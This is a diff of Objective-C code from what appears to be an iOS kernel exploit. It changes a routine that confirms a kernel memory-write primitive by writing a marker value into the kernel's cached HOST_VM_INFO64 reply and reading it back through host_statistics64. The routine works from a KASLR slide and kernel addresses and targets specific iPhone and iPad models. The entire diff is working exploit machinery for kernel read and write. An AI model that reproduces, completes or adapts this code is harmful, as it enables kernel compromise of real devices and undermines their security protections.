@@ -881,11 +881,11 @@ static void KSLideLogToContext(void *opaque, const char *message) {
     self.runtimeKernelBase = base;
     self.scratchAddress = scratch;
     self.ready = YES;
-    // S9's one-map zero carrier can report a completed load without having
-    // stored anything. Prove both its zero and value stores through the cached
-    // host_statistics64 reply before any write relies on them.
-    if ([self usesS9NativeZeroCarrier] &&
-        ![self proveS9CarriersWithError:error]) {
+    // A load can complete without having stored anything, and the two-map zero
+    // graph follows pointers that earlier stores put in place. On the iPhone 16
+    // family with legacy planes, see one store land first.
+    if ([self needsS9StoreProof] &&
+        ![self proveS9StoreWithError:error]) {
         self.ready = NO;
         return NO;
     }
@@ -1125,19 +1125,16 @@ static void KSLideLogToContext(void *opaque, const char *message) {
     return YES;
 }
 
-- (BOOL)usesS9NativeZeroCarrier {
+- (BOOL)needsS9StoreProof {
     return _target.hwxCPUSubtype == 9 &&
-        _target.zeroMapCount == 1 &&
-        _target.zeroTemplate &&
-        strcmp(_target.zeroTemplate, "zero_s9_template") == 0;
+        _target.readPostObjectLinkOffset == 0;
 }
 
-// A completed load doesn't show that its store landed: on iPad13,17 the same
-// result came back with the target unchanged. So before anything relies on the
-// S9 carriers, store a zero and then a known value into the cached
-// HOST_VM_INFO64 reply and read both back with host_statistics64. The kernel
-// overwrites that cache about once a second, so nothing has to be restored.
-- (BOOL)proveS9CarriersWithError:(NSError **)error {
+// Store a known value into the cached HOST_VM_INFO64 reply and read it back
+// with host_statistics64. The kernel overwrites that cache about once a second,
+// so nothing has to be restored. Only the maximum store is used: the zero store
+// is the one that needs its results.
+- (BOOL)proveS9StoreWithError:(NSError **)error {
     static const NSUInteger kProofOffset = 0x30;   // faults, never zero
     static const uint64_t kProofValue = 0x00000a5a5a5a5a50ULL;
     static const NSUInteger kProofAttempts = 4;
@@ -1145,50 +1142,34 @@ static void KSLideLogToContext(void *opaque, const char *message) {
     if (__builtin_add_overflow(_target.hostVMInfo64DataBase, self.slide,
                                &relay) ||
         kProofOffset + sizeof(uint64_t) > _target.hostVMInfo64Size) {
-        return [self fail:@"S9 carrier proof address overflow"
+        return [self fail:@"S9 store proof address overflow"
                      code:23 error:error];
     }
-    const uint64_t target = relay + kProofOffset;
-    _acceptsS9CompletedLoad = YES;
-    uint64_t before = 0, afterZero = 0, afterMax = 0;
+    uint64_t before = 0, after = 0;
     for (NSUInteger attempt = 1; attempt <= kProofAttempts; ++attempt) {
         kern_return_t kr = KERN_FAILURE;
         mach_msg_type_number_t count = 0;
-        // Fills the cache and uses up the rate limit, so the copies below
-        // return the cached bytes until the next refresh.
+        // Fills the cache and uses up the rate limit, so the copy below
+        // returns the cached bytes until the next refresh.
         NSData *prime = S9HostVMInfo64Copy(16, &kr, &count);
         if (!prime) break;
         before = KRWRead64(prime, kProofOffset);
-        if (![self zero64AtAddress:target error:error]) {
-            _acceptsS9CompletedLoad = NO;
-            return NO;
-        }
-        NSData *zeroed = S9HostVMInfo64Copy(1, &kr, &count);
-        afterZero = zeroed ? KRWRead64(zeroed, kProofOffset) : ~0ULL;
-        BOOL landed = NO;
-        if (before != 0 && afterZero == 0) {
-            if (![self write64MaxAtAddress:target value:kProofValue
-                                     error:error]) {
-                _acceptsS9CompletedLoad = NO;
-                return NO;
-            }
-            NSData *written = S9HostVMInfo64Copy(1, &kr, &count);
-            afterMax = written ? KRWRead64(written, kProofOffset) : ~0ULL;
-            landed = afterMax == kProofValue;
-        }
+        if (![self write64MaxAtAddress:relay + kProofOffset value:kProofValue
+                                 error:error]) return NO;
+        NSData *written = S9HostVMInfo64Copy(1, &kr, &count);
+        after = written ? KRWRead64(written, kProofOffset) : 0;
+        const BOOL landed = before != kProofValue && after == kProofValue;
         [self emit:[NSString stringWithFormat:
-            @"S9_CARRIER_PROOF attempt=%lu before=%@ zero=%@ max=%@ landed=%d",
-            (unsigned long)attempt, KRWHex64(before), KRWHex64(afterZero),
-            KRWHex64(afterMax), landed]];
+            @"S9_STORE_PROOF attempt=%lu before=%@ after=%@ landed=%d",
+            (unsigned long)attempt, KRWHex64(before), KRWHex64(after), landed]];
         if (landed) return YES;
         // A refresh between the store and the copy looks like a miss. Start
         // the next attempt in a fresh cache window.
         usleep(1100 * 1000);
     }
-    _acceptsS9CompletedLoad = NO;
     return [self fail:[NSString stringWithFormat:
-        @"S9 carriers loaded but their stores were not observed: before=%@ zero=%@ max=%@",
-        KRWHex64(before), KRWHex64(afterZero), KRWHex64(afterMax)] code:23 error:error];
+        @"S9 store loaded but was not observed: before=%@ after=%@",
+        KRWHex64(before), KRWHex64(after)] code:23 error:error];
 }
 
 @end
